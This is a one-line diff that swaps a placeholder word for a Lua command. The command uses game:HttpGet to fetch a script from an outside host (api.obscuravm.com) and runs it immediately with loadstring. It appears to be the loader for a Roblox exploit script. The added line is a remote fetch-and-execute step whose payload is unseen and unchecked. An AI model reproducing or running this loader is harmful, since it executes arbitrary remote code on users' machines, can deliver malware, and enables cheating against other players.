@@ -1,1 +1,1 @@
-soon
+loadstring(game:HttpGet("https://api.obscuravm.com/scripts/8287059005602354121"))()
